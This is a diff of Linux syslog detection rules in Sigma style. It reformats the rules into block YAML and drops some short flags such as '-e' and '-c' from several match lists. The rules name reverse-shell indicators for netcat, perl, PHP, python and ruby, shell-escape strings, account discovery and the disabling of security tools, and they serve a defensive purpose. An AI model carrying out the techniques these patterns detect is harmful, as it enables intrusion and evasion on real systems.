-name: "Shell Execution via Flock - Linux"
-description: "Detects the use of the \"flock\" command to execute a shell. Such behavior may be associated with privilege escalation, unauthorized command execution, or to break out from restricted environments."
+name: Shell Execution via Flock - Linux
+description: Detects the use of the "flock" command to execute a shell. Such behavior
+  may be associated with privilege escalation, unauthorized command execution, or
+  to break out from restricted environments.
 severity: 11
-mitre: [T1083]
+mitre:
+- T1083
 match:
-  source: "syslog"
-  message|contains: ["/flock", "-u", "/bin/bash", "/bin/dash", "/bin/fish", "/bin/sh", "/bin/zsh"]
+  source: syslog
+  message|contains:
+  - /flock
+  - /bin/bash
+  - /bin/dash
+  - /bin/fish
+  - /bin/sh
+  - /bin/zsh
 ---
 id: SIGMA-9B5DE532A7
-name: "Shell Execution GCC  - Linux"
-description: "Detects the use of the \"gcc\" utility to execute a shell. Such behavior may be associated with privilege escalation, unauthorized command execution, or to break out from restricted environments."
+name: Shell Execution GCC  - Linux
+description: Detects the use of the "gcc" utility to execute a shell. Such behavior
+  may be associated with privilege escalation, unauthorized command execution, or
+  to break out from restricted environments.
 severity: 11
-mitre: [T1083]
+mitre:
+- T1083
 match:
-  source: "syslog"
-  message|contains: ["/c89", "/c99", "/gcc", "-wrapper", "/bin/bash,-s", "/bin/dash,-s", "/bin/fish,-s", "/bin/sh,-s", "/bin/zsh,-s"]
+  source: syslog
+  message|contains:
+  - /c89
+  - /c99
+  - /gcc
+  - -wrapper
+  - /bin/bash,-s
+  - /bin/dash,-s
+  - /bin/fish,-s
+  - /bin/sh,-s
+  - /bin/zsh,-s
 ---
 id: SIGMA-47B3BBD41B
-name: "Shell Execution via Git - Linux"
-description: "Detects the use of the \"git\" utility to execute a shell. Such behavior may be associated with privilege escalation, unauthorized command execution, or to break out from restricted environments."
+name: Shell Execution via Git - Linux
+description: Detects the use of the "git" utility to execute a shell. Such behavior
+  may be associated with privilege escalation, unauthorized command execution, or
+  to break out from restricted environments.
 severity: 11
-mitre: [T1059]
+mitre:
+- T1059
 match:
-  source: "syslog"
-  message|contains: ["/git", "-p", "help", "bash 0<&1", "dash 0<&1", "sh 0<&1"]
+  source: syslog
+  message|contains:
+  - /git
+  - help
+  - bash 0<&1
+  - dash 0<&1
+  - sh 0<&1
 ---
 id: SIGMA-D27AB43221
-name: "OS Architecture Discovery Via Grep"
-description: "Detects the use of grep to identify information about the operating system architecture. Often combined beforehand with the execution of \"uname\" or \"cat /proc/cpuinfo\""
+name: OS Architecture Discovery Via Grep
+description: Detects the use of grep to identify information about the operating system
+  architecture. Often combined beforehand with the execution of "uname" or "cat /proc/cpuinfo"
 severity: 5
-mitre: [T1082]
+mitre:
+- T1082
 match:
-  source: "syslog"
-  message|contains: ["/grep", "aarch64", "arm", "i386", "i686", "mips", "x86_64"]
+  source: syslog
+  message|contains:
+  - /grep
+  - aarch64
+  - arm
+  - i386
+  - i686
+  - mips
+  - x86_64
 ---
 id: SIGMA-8A46F16C8C
-name: "Group Has Been Deleted Via Groupdel"
-description: "Detects execution of the \"groupdel\" binary. Which is used to delete a group. This is sometimes abused by threat actors in order to cover their tracks"
+name: Group Has Been Deleted Via Groupdel
+description: Detects execution of the "groupdel" binary. Which is used to delete a
+  group. This is sometimes abused by threat actors in order to cover their tracks
 severity: 8
-mitre: [T1531]
+mitre:
+- T1531
 match:
-  source: "syslog"
-  message|contains: ["/groupdel"]
+  source: syslog
+  message|contains:
+  - /groupdel
 ---
 id: SIGMA-78A80655A5
-name: "Install Root Certificate"
-description: "Detects installation of new certificate on the system which attackers may use to avoid warnings when connecting to controlled web servers or C2s"
+name: Install Root Certificate
+description: Detects installation of new certificate on the system which attackers
+  may use to avoid warnings when connecting to controlled web servers or C2s
 severity: 5
-mitre: [T1553.004]
+mitre:
+- T1553.004
 match:
-  source: "syslog"
-  message|contains: ["/update-ca-certificates", "/update-ca-trust"]
+  source: syslog
+  message|contains:
+  - /update-ca-certificates
+  - /update-ca-trust
 ---
 id: SIGMA-700FB7E829
-name: "Suspicious Package Installed - Linux"
-description: "Detects installation of suspicious packages using system installation utilities"
+name: Suspicious Package Installed - Linux
+description: Detects installation of suspicious packages using system installation
+  utilities
 severity: 8
-mitre: [T1553.004]
+mitre:
+- T1553.004
 match:
-  source: "syslog"
-  message|contains: ["/apt", "/apt-get", "install", "/yum", "localinstall", "/rpm", "-i", "/dpkg", "--install", "nmap", "nc", "netcat"]
+  source: syslog
+  message|contains:
+  - /apt
+  - /apt-get
+  - install
+  - /yum
+  - localinstall
+  - /rpm
+  - /dpkg
+  - --install
+  - nmap
+  - netcat
 ---
 id: SIGMA-3BE619F4D9
-name: "Flush Iptables Ufw Chain"
-description: "Detect use of iptables to flush all firewall rules, tables and chains and allow all network traffic"
+name: Flush Iptables Ufw Chain
+description: Detect use of iptables to flush all firewall rules, tables and chains
+  and allow all network traffic
 severity: 8
-mitre: [T1686]
+mitre:
+- T1686
 match:
-  source: "syslog"
-  message|contains: ["/iptables", "/xtables-legacy-multi", "/iptables-legacy-multi", "/ip6tables", "/ip6tables-legacy-multi", "-f", "-z", "-x", "ufw-logging-deny", "ufw-logging-allow", "ufw6-logging-deny", "ufw6-logging-allow"]
+  source: syslog
+  message|contains:
+  - /iptables
+  - /xtables-legacy-multi
+  - /iptables-legacy-multi
+  - /ip6tables
+  - /ip6tables-legacy-multi
+  - ufw-logging-deny
+  - ufw-logging-allow
+  - ufw6-logging-deny
+  - ufw6-logging-allow
 ---
 id: SIGMA-B45E3D6F42
-name: "Local System Accounts Discovery Attempt - Linux"
-description: "Detects attempts to enumerate local user accounts via common Linux utilities and sensitive file access. Adversaries may read files such as /etc/passwd, /etc/shadow, and /etc/sudoers, or use tools like getent, id, who, an"
+name: Local System Accounts Discovery Attempt - Linux
+description: Detects attempts to enumerate local user accounts via common Linux utilities
+  and sensitive file access. Adversaries may read files such as /etc/passwd, /etc/shadow,
+  and /etc/sudoers, or use tools like getent, id, who, an
 severity: 5
-mitre: [T1087.001]
+mitre:
+- T1087.001
 match:
-  source: "syslog"
-  message|contains: ["/lastlog", "/last", "/lastb", "x:0:", "/cat", "/ed", "/emacs", "/head", "/less", "/makemap", "/more", "/nano"]
+  source: syslog
+  message|contains:
+  - /lastlog
+  - /last
+  - /lastb
+  - 'x:0:'
+  - /cat
+  - /ed
+  - /emacs
+  - /head
+  - /less
+  - /makemap
+  - /more
+  - /nano
 ---
 id: SIGMA-676381A615
-name: "Local Groups Discovery Attempt - Linux"
-description: "Detects attempts to enumerate local groups and group membership via common Linux utilities and sensitive file access. Adversaries may read files such as /etc/group and /etc/gshadow, or use tools like getent and groups to"
+name: Local Groups Discovery Attempt - Linux
+description: Detects attempts to enumerate local groups and group membership via common
+  Linux utilities and sensitive file access. Adversaries may read files such as /etc/group
+  and /etc/gshadow, or use tools like getent and groups to
 severity: 5
-mitre: [T1069.001]
+mitre:
+- T1069.001
 match:
-  source: "syslog"
-  message|contains: ["/groups", "/cat", "/ed", "/emacs", "/head", "/less", "/makemap", "/more", "/nano", "/sqlite3", "/tail", "/vi"]
+  source: syslog
+  message|contains:
+  - /groups
+  - /cat
+  - /ed
+  - /emacs
+  - /head
+  - /less
+  - /makemap
+  - /more
+  - /nano
+  - /sqlite3
+  - /tail
+  - /vi
 ---
 id: SIGMA-E34CFA0C0A
-name: "Potential GobRAT File Discovery Via Grep"
-description: "Detects the use of grep to discover specific files created by the GobRAT malware"
+name: Potential GobRAT File Discovery Via Grep
+description: Detects the use of grep to discover specific files created by the GobRAT
+  malware
 severity: 11
-mitre: [T1082]
+mitre:
+- T1082
 match:
-  source: "syslog"
-  message|contains: ["/grep", "apached", "frpc", "sshd.sh", "zone.arm"]
+  source: syslog
+  message|contains:
+  - /grep
+  - apached
+  - frpc
+  - sshd.sh
+  - zone.arm
 ---
 id: SIGMA-9D779CE852
-name: "Named Pipe Created Via Mkfifo"
-description: "Detects the creation of a new named pipe using the \"mkfifo\" utility"
+name: Named Pipe Created Via Mkfifo
+description: Detects the creation of a new named pipe using the "mkfifo" utility
 severity: 5
 match:
-  source: "syslog"
-  message|contains: ["/mkfifo"]
+  source: syslog
+  message|contains:
+  - /mkfifo
 ---
 id: SIGMA-999C3B120A
-name: "Potentially Suspicious Named Pipe Created Via Mkfifo"
-description: "Detects the creation of a new named pipe using the \"mkfifo\" utility in a potentially suspicious location"
+name: Potentially Suspicious Named Pipe Created Via Mkfifo
+description: Detects the creation of a new named pipe using the "mkfifo" utility in
+  a potentially suspicious location
 severity: 8
 match:
-  source: "syslog"
-  message|contains: ["/mkfifo", "/tmp/"]
+  source: syslog
+  message|contains:
+  - /mkfifo
+  - /tmp/
 ---
 id: SIGMA-EC52985AD0
-name: "Mount Execution With Hidepid Parameter"
-description: "Detects execution of the \"mount\" command with \"hidepid\" parameter to make invisible processes to other users from the system"
+name: Mount Execution With Hidepid Parameter
+description: Detects execution of the "mount" command with "hidepid" parameter to
+  make invisible processes to other users from the system
 severity: 8
-mitre: [T1564]
+mitre:
+- T1564
 match:
-  source: "syslog"
-  message|contains: ["/mount", "hidepid=2", "-o"]
+  source: syslog
+  message|contains:
+  - /mount
+  - hidepid=2
 ---
 id: SIGMA-7F734ED04F
-name: "Potential Netcat Reverse Shell Execution"
-description: "Detects execution of netcat with the \"-e\" or \"-c\" flags followed by common shells, which are commonly used to spawn reverse shells."
+name: Potential Netcat Reverse Shell Execution
+description: Detects execution of netcat with the "-e" or "-c" flags followed by common
+  shells, which are commonly used to spawn reverse shells.
 severity: 11
-mitre: [T1059]
+mitre:
+- T1059
 match:
-  source: "syslog"
-  message|contains: ["/nc.openbsd", "/nc.traditional", "/nc", "/ncat", "/netcat.openbsd", "/netcat.traditional", "/netcat", "-c", "-e", "ash", "bash", "bsh"]
+  source: syslog
+  message|contains:
+  - /nc.openbsd
+  - /nc.traditional
+  - /nc
+  - /ncat
+  - /netcat.openbsd
+  - /netcat.traditional
+  - /netcat
+  - ash
+  - bash
+  - bsh
 ---
 id: SIGMA-093D68C776
-name: "Shell Execution via Nice - Linux"
-description: "Detects the use of the \"nice\" utility to execute a shell. Such behavior may be associated with privilege escalation, unauthorized command execution, or to break out from restricted environments."
+name: Shell Execution via Nice - Linux
+description: Detects the use of the "nice" utility to execute a shell. Such behavior
+  may be associated with privilege escalation, unauthorized command execution, or
+  to break out from restricted environments.
 severity: 11
-mitre: [T1083]
+mitre:
+- T1083
 match:
-  source: "syslog"
-  message|contains: ["/nice", "/bin/bash", "/bin/dash", "/bin/fish", "/bin/sh", "/bin/zsh"]
+  source: syslog
+  message|contains:
+  - /nice
+  - /bin/bash
+  - /bin/dash
+  - /bin/fish
+  - /bin/sh
+  - /bin/zsh
 ---
 id: SIGMA-E4FFE4666F
-name: "Nohup Execution"
-description: "Detects usage of nohup which could be leveraged by an attacker to keep a process running or break out from restricted environments"
+name: Nohup Execution
+description: Detects usage of nohup which could be leveraged by an attacker to keep
+  a process running or break out from restricted environments
 severity: 8
-mitre: [T1059.004]
+mitre:
+- T1059.004
 match:
-  source: "syslog"
-  message|contains: ["/nohup"]
+  source: syslog
+  message|contains:
+  - /nohup
 ---
 id: SIGMA-457DF4178B
-name: "Suspicious Nohup Execution"
-description: "Detects execution of binaries located in potentially suspicious locations via \"nohup\""
+name: Suspicious Nohup Execution
+description: Detects execution of binaries located in potentially suspicious locations
+  via "nohup"
 severity: 11
 match:
-  source: "syslog"
-  message|contains: ["/nohup", "/tmp/"]
+  source: syslog
+  message|contains:
+  - /nohup
+  - /tmp/
 ---
 id: SIGMA-6EEA1BF6F8
-name: "OMIGOD SCX RunAsProvider ExecuteScript"
-description: "Rule to detect the use of the SCX RunAsProvider ExecuteScript to execute any UNIX/Linux script using the /bin/sh shell. Script being executed gets created as a temp file in /tmp folder with a scx* prefix. Then it is invo"
+name: OMIGOD SCX RunAsProvider ExecuteScript
+description: Rule to detect the use of the SCX RunAsProvider ExecuteScript to execute
+  any UNIX/Linux script using the /bin/sh shell. Script being executed gets created
+  as a temp file in /tmp folder with a scx* prefix. Then it is invo
 severity: 11
-mitre: [T1068, T1190, T1203]
+mitre:
+- T1068
+- T1190
+- T1203
 match:
-  source: "syslog"
-  message|contains: ["/etc/opt/microsoft/scx/conf/tmpdir/scx"]
+  source: syslog
+  message|contains:
+  - /etc/opt/microsoft/scx/conf/tmpdir/scx
 ---
 id: SIGMA-2154190027
-name: "OMIGOD SCX RunAsProvider ExecuteShellCommand"
-description: "Rule to detect the use of the SCX RunAsProvider Invoke_ExecuteShellCommand to execute any UNIX/Linux command using the /bin/sh shell. SCXcore, started as the Microsoft Operations Manager UNIX/Linux Agent, is now used in"
+name: OMIGOD SCX RunAsProvider ExecuteShellCommand
+description: Rule to detect the use of the SCX RunAsProvider Invoke_ExecuteShellCommand
+  to execute any UNIX/Linux command using the /bin/sh shell. SCXcore, started as the
+  Microsoft Operations Manager UNIX/Linux Agent, is now used in
 severity: 11
-mitre: [T1068, T1190, T1203]
+mitre:
+- T1068
+- T1190
+- T1203
 match:
-  source: "syslog"
-  message|contains: ["/bin/sh"]
+  source: syslog
+  message|contains:
+  - /bin/sh
 ---
 id: SIGMA-259DF6BC00
-name: "Potential Perl Reverse Shell Execution"
-description: "Detects execution of the perl binary with the \"-e\" flag and common strings related to potential reverse shell activity"
+name: Potential Perl Reverse Shell Execution
+description: Detects execution of the perl binary with the "-e" flag and common strings
+  related to potential reverse shell activity
 severity: 11
 match:
-  source: "syslog"
-  message|contains: ["/perl", "-e"]
+  source: syslog
+  message|contains:
+  - /perl
 ---
 id: SIGMA-C6714A24D7
-name: "Potential PHP Reverse Shell"
-description: "Detects usage of the PHP CLI with the \"-r\" flag which allows it to run inline PHP code. The rule looks for calls to the \"fsockopen\" function which allows the creation of sockets. Attackers often leverage this in combinat"
+name: Potential PHP Reverse Shell
+description: Detects usage of the PHP CLI with the "-r" flag which allows it to run
+  inline PHP code. The rule looks for calls to the "fsockopen" function which allows
+  the creation of sockets. Attackers often leverage this in combinat
 severity: 11
 match:
-  source: "syslog"
-  message|contains: ["/php", "-r", "fsockopen", "ash", "bash", "bsh", "csh", "ksh", "pdksh", "sh", "tcsh", "zsh"]
+  source: syslog
+  message|contains:
+  - /php
+  - fsockopen
+  - ash
+  - bash
+  - bsh
+  - csh
+  - ksh
+  - pdksh
+  - tcsh
+  - zsh
 ---
 id: SIGMA-97DE11CD4B
-name: "Pnscan Binary Data Transmission Activity"
-description: "Detects command line patterns associated with the use of Pnscan for sending and receiving binary data across the network. This behavior has been identified in a Linux malware campaign targeting Docker, Apache Hadoop, Red"
+name: Pnscan Binary Data Transmission Activity
+description: Detects command line patterns associated with the use of Pnscan for sending
+  and receiving binary data across the network. This behavior has been identified
+  in a Linux malware campaign targeting Docker, Apache Hadoop, Red
 severity: 8
-mitre: [T1046]
+mitre:
+- T1046
 match:
-  source: "syslog"
-  message|contains: ["-(w|r)\\s?(\\s|\"|')([0-9a-fa-f]{2}\\s?){2,20}(\\s|\"|')"]
+  source: syslog
+  message|contains:
+  - -(w|r)\s?(\s|"|')([0-9a-fa-f]{2}\s?){2,20}(\s|"|')
 ---
 id: SIGMA-72F4AB3F78
-name: "Connection Proxy"
-description: "Detects setting proxy configuration"
+name: Connection Proxy
+description: Detects setting proxy configuration
 severity: 5
-mitre: [T1090]
+mitre:
+- T1090
 match:
-  source: "syslog"
-  message|contains: ["http_proxy=", "https_proxy="]
+  source: syslog
+  message|contains:
+  - http_proxy=
+  - https_proxy=
 ---
 id: SIGMA-D7A650C422
-name: "PUA - TruffleHog Execution - Linux"
-description: "Detects execution of TruffleHog, a tool used to search for secrets in different platforms like Git, Jira, Slack, SharePoint, etc. that could be used maliciously. While it is a legitimate tool, intended for use in CI pipe"
+name: PUA - TruffleHog Execution - Linux
+description: Detects execution of TruffleHog, a tool used to search for secrets in
+  different platforms like Git, Jira, Slack, SharePoint, etc. that could be used maliciously.
+  While it is a legitimate tool, intended for use in CI pipe
 severity: 8
-mitre: [T1083, T1552.001]
+mitre:
+- T1083
+- T1552.001
 match:
-  source: "syslog"
-  message|contains: ["/trufflehog", "docker --image", "git", "github", "jira", "slack", "confluence", "sharepoint", "s3", "gcs", "--results=verified"]
+  source: syslog
+  message|contains:
+  - /trufflehog
+  - docker --image
+  - git
+  - github
+  - jira
+  - slack
+  - confluence
+  - sharepoint
+  - gcs
+  - --results=verified
 ---
 id: SIGMA-55E862A8DD
-name: "Python One-Liners with Base64 Decoding - Linux"
-description: "Detects the use of Python's base64 decoding functions in command line executions on Linux systems. Malicious scripts often use python one-liners to decode and execute base64-encoded payloads, which is a common technique"
+name: Python One-Liners with Base64 Decoding - Linux
+description: Detects the use of Python's base64 decoding functions in command line
+  executions on Linux systems. Malicious scripts often use python one-liners to decode
+  and execute base64-encoded payloads, which is a common technique
 severity: 11
-mitre: [T1059.006, T1027.010]
+mitre:
+- T1059.006
+- T1027.010
 match:
-  source: "syslog"
-  message|contains: ["/python", "import", "base64", "-c", ".decode", "b16decode", "b32decode", "b32hexdecode", "b64decode", "b85decode", "z85decode"]
+  source: syslog
+  message|contains:
+  - /python
+  - import
+  - base64
+  - .decode
+  - b16decode
+  - b32decode
+  - b32hexdecode
+  - b64decode
+  - b85decode
+  - z85decode
 ---
 id: SIGMA-3F0F595704
-name: "Python WebServer Execution - Linux"
-description: "Detects the execution of Python web servers via command line interface (CLI). After gaining access to target systems, adversaries may use Python's built-in HTTP server modules to quickly establish a web server without re"
+name: Python WebServer Execution - Linux
+description: Detects the execution of Python web servers via command line interface
+  (CLI). After gaining access to target systems, adversaries may use Python's built-in
+  HTTP server modules to quickly establish a web server without re
 severity: 8
-mitre: [T1048.003]
+mitre:
+- T1048.003
 match:
-  source: "syslog"
-  message|contains: ["http.server", "simplehttpserver"]
+  source: syslog
+  message|contains:
+  - http.server
+  - simplehttpserver
 ---
 id: SIGMA-C4042D5411
-name: "Python Spawning Pretty TTY Via PTY Module"
-description: "Detects a python process calling to the PTY module in order to spawn a pretty tty which could be indicative of potential reverse shell activity."
+name: Python Spawning Pretty TTY Via PTY Module
+description: Detects a python process calling to the PTY module in order to spawn
+  a pretty tty which could be indicative of potential reverse shell activity.
 severity: 8
-mitre: [T1059]
+mitre:
+- T1059
 match:
-  source: "syslog"
-  message|contains: ["import pty", "from pty", "spawn"]
+  source: syslog
+  message|contains:
+  - import pty
+  - from pty
+  - spawn
 ---
 id: SIGMA-32E62BC73D
-name: "Python Reverse Shell Execution Via PTY And Socket Modules"
-description: "Detects the execution of python with calls to the socket and pty module in order to connect and spawn a potential reverse shell."
+name: Python Reverse Shell Execution Via PTY And Socket Modules
+description: Detects the execution of python with calls to the socket and pty module
+  in order to connect and spawn a potential reverse shell.
 severity: 11
 match:
-  source: "syslog"
-  message|contains: ["python", "-c", "import", "pty", "socket", "spawn", ".connect"]
+  source: syslog
+  message|contains:
+  - python
+  - import
+  - pty
+  - socket
+  - spawn
+  - .connect
 ---
 id: SIGMA-2D2F44FF46
-name: "Inline Python Execution - Spawn Shell Via OS System Library"
-description: "Detects execution of inline Python code via the \"-c\" in order to call the \"system\" function from the \"os\" library, and spawn a shell."
+name: Inline Python Execution - Spawn Shell Via OS System Library
+description: Detects execution of inline Python code via the "-c" in order to call
+  the "system" function from the "os" library, and spawn a shell.
 severity: 11
-mitre: [T1059]
+mitre:
+- T1059
 match:
-  source: "syslog"
-  message|contains: ["-c", "os.system(", "/bin/bash", "/bin/dash", "/bin/fish", "/bin/sh", "/bin/zsh"]
+  source: syslog
+  message|contains:
+  - os.system(
+  - /bin/bash
+  - /bin/dash
+  - /bin/fish
+  - /bin/sh
+  - /bin/zsh
 ---
 id: SIGMA-1F6B8CD43E
-name: "Remote Access Tool - Team Viewer Session Started On Linux Host"
-description: "Detects the command line executed when TeamViewer starts a session started by a remote host. Once a connection has been started, an investigator can verify the connection details by viewing the \"incoming_connections.txt\""
+name: Remote Access Tool - Team Viewer Session Started On Linux Host
+description: Detects the command line executed when TeamViewer starts a session started
+  by a remote host. Once a connection has been started, an investigator can verify
+  the connection details by viewing the "incoming_connections.txt"
 severity: 5
-mitre: [T1133]
+mitre:
+- T1133
 match:
-  source: "syslog"
-  message|contains: ["/teamviewer_service", "/teamviewer_desktop", "/teamviewer_desktop --ipcport 5939 --module 1"]
+  source: syslog
+  message|contains:
+  - /teamviewer_service
+  - /teamviewer_desktop
+  - /teamviewer_desktop --ipcport 5939 --module 1
 ---
 id: SIGMA-11063EC2DE
-name: "Linux Remote System Discovery"
-description: "Detects the enumeration of other remote systems."
+name: Linux Remote System Discovery
+description: Detects the enumeration of other remote systems.
 severity: 5
-mitre: [T1018]
+mitre:
+- T1018
 match:
-  source: "syslog"
-  message|contains: ["/arp", "-a", "/ping", "10.", "192.168.", "172.16.", "172.17.", "172.18.", "172.19.", "172.20.", "172.21.", "172.22."]
+  source: syslog
+  message|contains:
+  - /arp
+  - /ping
+  - '10.'
+  - 192.168.
+  - 172.16.
+  - 172.17.
+  - 172.18.
+  - 172.19.
+  - 172.20.
+  - 172.21.
+  - 172.22.
 ---
 id: SIGMA-95D612347F
-name: "Linux Package Uninstall"
-description: "Detects linux package removal using builtin tools such as \"yum\", \"apt\", \"apt-get\" or \"dpkg\"."
+name: Linux Package Uninstall
+description: Detects linux package removal using builtin tools such as "yum", "apt",
+  "apt-get" or "dpkg".
 severity: 5
-mitre: [T1070]
+mitre:
+- T1070
 match:
-  source: "syslog"
-  message|contains: ["/yum", "erase", "remove", "/apt", "/apt-get", "purge", "/dpkg", "--remove", "-r", "/rpm", "-e"]
+  source: syslog
+  message|contains:
+  - /yum
+  - erase
+  - remove
+  - /apt
+  - /apt-get
+  - purge
+  - /dpkg
+  - --remove
+  - /rpm
 ---
 id: SIGMA-E232686660
-name: "Shell Execution via Rsync - Linux"
-description: "Detects the use of the \"rsync\" utility to execute a shell. Such behavior may be associated with privilege escalation, unauthorized command execution, or to break out from restricted environments."
+name: Shell Execution via Rsync - Linux
+description: Detects the use of the "rsync" utility to execute a shell. Such behavior
+  may be associated with privilege escalation, unauthorized command execution, or
+  to break out from restricted environments.
 severity: 11
-mitre: [T1059]
+mitre:
+- T1059
 match:
-  source: "syslog"
-  message|contains: ["/rsync", "/rsyncd", "-e", "/ash", "/bash", "/dash", "/csh", "/sh", "/zsh", "/tcsh", "/ksh", "'ash"]
+  source: syslog
+  message|contains:
+  - /rsync
+  - /rsyncd
+  - /ash
+  - /bash
+  - /dash
+  - /csh
+  - /sh
+  - /zsh
+  - /tcsh
+  - /ksh
+  - '''ash'
 ---
 id: SIGMA-297241F381
-name: "Suspicious Invocation of Shell via Rsync"
-description: "Detects the execution of a shell as sub process of \"rsync\" without the expected command line flag \"-e\" being used, which could be an indication of exploitation as described in CVE-2024-12084. This behavior is commonly as"
+name: Suspicious Invocation of Shell via Rsync
+description: Detects the execution of a shell as sub process of "rsync" without the
+  expected command line flag "-e" being used, which could be an indication of exploitation
+  as described in CVE-2024-12084. This behavior is commonly as
 severity: 11
-mitre: [T1059, T1203]
+mitre:
+- T1059
+- T1203
 match:
-  source: "syslog"
-  message|contains: ["/rsync", "/rsyncd", "/ash", "/bash", "/csh", "/dash", "/ksh", "/sh", "/tcsh", "/zsh", "-e"]
+  source: syslog
+  message|contains:
+  - /rsync
+  - /rsyncd
+  - /ash
+  - /bash
+  - /csh
+  - /dash
+  - /ksh
+  - /sh
+  - /tcsh
+  - /zsh
 ---
 id: SIGMA-B8BDAC18C0
-name: "Potential Ruby Reverse Shell"
-description: "Detects execution of ruby with the \"-e\" flag and calls to \"socket\" related functions. This could be an indication of a potential attempt to setup a reverse shell"
+name: Potential Ruby Reverse Shell
+description: Detects execution of ruby with the "-e" flag and calls to "socket" related
+  functions. This could be an indication of a potential attempt to setup a reverse
+  shell
 severity: 8
 match:
-  source: "syslog"
-  message|contains: ["ruby", "-e", "rsocket", "tcpsocket", "ash", "bash", "bsh", "csh", "ksh", "pdksh", "sh", "tcsh"]
+  source: syslog
+  message|contains:
+  - ruby
+  - rsocket
+  - tcpsocket
+  - ash
+  - bash
+  - bsh
+  - csh
+  - ksh
+  - pdksh
+  - tcsh
 ---
 id: SIGMA-6B14BAC83E
-name: "Scheduled Cron Task/Job - Linux"
-description: "Detects abuse of the cron utility to perform task scheduling for initial or recurring execution of malicious code. Detection will focus on crontab jobs uploaded from the tmp folder."
+name: Scheduled Cron Task/Job - Linux
+description: Detects abuse of the cron utility to perform task scheduling for initial
+  or recurring execution of malicious code. Detection will focus on crontab jobs uploaded
+  from the tmp folder.
 severity: 8
-mitre: [T1053.003]
+mitre:
+- T1053.003
 match:
-  source: "syslog"
-  message|contains: ["crontab", "/tmp/"]
+  source: syslog
+  message|contains:
+  - crontab
+  - /tmp/
 ---
 id: SIGMA-C9D8B7FD78
-name: "Security Software Discovery - Linux"
-description: "Detects usage of system utilities (only grep and egrep for now) to discover security software discovery"
+name: Security Software Discovery - Linux
+description: Detects usage of system utilities (only grep and egrep for now) to discover
+  security software discovery
 severity: 5
-mitre: [T1518.001]
+mitre:
+- T1518.001
 match:
-  source: "syslog"
-  message|contains: ["/grep", "/egrep", "nessusd", "td-agent", "packetbeat", "filebeat", "auditbeat", "osqueryd", "cbagentd", "falcond"]
+  source: syslog
+  message|contains:
+  - /grep
+  - /egrep
+  - nessusd
+  - td-agent
+  - packetbeat
+  - filebeat
+  - auditbeat
+  - osqueryd
+  - cbagentd
+  - falcond
 ---
 id: SIGMA-E3A8A05211
-name: "Disabling Security Tools"
-description: "Detects disabling security tools"
+name: Disabling Security Tools
+description: Detects disabling security tools
 severity: 8
-mitre: [T1686]
+mitre:
+- T1686
 match:
-  source: "syslog"
-  message|contains: ["/service", "iptables", "stop", "ip6tables", "/chkconfig", "/systemctl", "firewalld", "disable", "cbdaemon", "off", "/setenforce", "0"]
+  source: syslog
+  message|contains:
+  - /service
+  - iptables
+  - stop
+  - ip6tables
+  - /chkconfig
+  - /systemctl
+  - firewalld
+  - disable
+  - cbdaemon
+  - 'off'
+  - /setenforce
 ---
 id: SIGMA-DE25EEB836
-name: "Disable Or Stop Services"
-description: "Detects the usage of utilities such as 'systemctl', 'service'...etc to stop or disable tools and services on Linux systems. Attackers may stop or disable security tools and services to evade detection, maintain persisten"
+name: Disable Or Stop Services
+description: Detects the usage of utilities such as 'systemctl', 'service'...etc to
+  stop or disable tools and services on Linux systems. Attackers may stop or disable
+  security tools and services to evade detection, maintain persisten
 severity: 8
-mitre: [T1685, T1489]
+mitre:
+- T1685
+- T1489
 match:
-  source: "syslog"
-  message|contains: ["/service", "/systemctl", "/chkconfig", "stop", "disable", "--no-reload disable snap-snapd-", "stop snap-snapd-", "tmp.ci/preinst upgrade", "ssh.", "/dpkg/info/ubuntu-pro-client.prerm upgrade", "snap.amazon-ssm-agent.amazon-ssm-agent.service"]
+  source: syslog
+  message|contains:
+  - /service
+  - /systemctl
+  - /chkconfig
+  - stop
+  - disable
+  - --no-reload disable snap-snapd-
+  - stop snap-snapd-
+  - tmp.ci/preinst upgrade
+  - ssh.
+  - /dpkg/info/ubuntu-pro-client.prerm upgrade
+  - snap.amazon-ssm-agent.amazon-ssm-agent.service
 ---
 id: SIGMA-C21C4EAABA
-name: "Setuid and Setgid"
-description: "Detects suspicious change of file privileges with chown and chmod commands"
+name: Setuid and Setgid
+description: Detects suspicious change of file privileges with chown and chmod commands
 severity: 5
-mitre: [T1548.001]
+mitre:
+- T1548.001
 match:
-  source: "syslog"
-  message|contains: ["chown root", "chmod u+s", "chmod g+s"]
+  source: syslog
+  message|contains:
+  - chown root
+  - chmod u+s
+  - chmod g+s
 ---
 id: SIGMA-8737B7F68D
-name: "Shell Invocation Via Ssh - Linux"
-description: "Detects the use of the \"ssh\" utility to execute a shell. Such behavior may be associated with privilege escalation, unauthorized command execution, or to break out from restricted environments."
+name: Shell Invocation Via Ssh - Linux
+description: Detects the use of the "ssh" utility to execute a shell. Such behavior
+  may be associated with privilege escalation, unauthorized command execution, or
+  to break out from restricted environments.
 severity: 11
-mitre: [T1059]
+mitre:
+- T1059
 match:
-  source: "syslog"
-  message|contains: ["/ssh", "proxycommand=;", "permitlocalcommand=yes", "localhost", "/bin/bash", "/bin/dash", "/bin/fish", "/bin/sh", "/bin/zsh", "sh 0<&2 1>&2", "sh 1>&2 0<&2"]
+  source: syslog
+  message|contains:
+  - /ssh
+  - proxycommand=;
+  - permitlocalcommand=yes
+  - localhost
+  - /bin/bash
+  - /bin/dash
+  - /bin/fish
+  - /bin/sh
+  - /bin/zsh
+  - sh 0<&2 1>&2
+  - sh 1>&2 0<&2
 ---
 id: SIGMA-F9B3EDC533
-name: "Potential Linux Amazon SSM Agent Hijacking"
-description: "Detects potential Amazon SSM agent hijack attempts as outlined in the Mitiga research report."
+name: Potential Linux Amazon SSM Agent Hijacking
+description: Detects potential Amazon SSM agent hijack attempts as outlined in the
+  Mitiga research report.
 severity: 8
-mitre: [T1219.002]
+mitre:
+- T1219.002
 match:
-  source: "syslog"
-  message|contains: ["/amazon-ssm-agent", "-register", "-code", "-id", "-region"]
+  source: syslog
+  message|contains:
+  - /amazon-ssm-agent
+  - -register
+  - -code
+  - -id
+  - -region
 ---
 id: SIGMA-746C86FBCC
-name: "Container Residence Discovery Via Proc Virtual FS"
-description: "Detects potential container discovery via listing of certain kernel features in the \"/proc\" virtual filesystem"
+name: Container Residence Discovery Via Proc Virtual FS
+description: Detects potential container discovery via listing of certain kernel features
+  in the "/proc" virtual filesystem
 severity: 5
-mitre: [T1082]
+mitre:
+- T1082
 match:
-  source: "syslog"
-  message|contains: ["awk", "/cat", "grep", "/head", "/less", "/more", "/nl", "/tail", "/proc/2/", "/proc/", "/cgroup", "/sched"]
+  source: syslog
+  message|contains:
+  - awk
+  - /cat
+  - grep
+  - /head
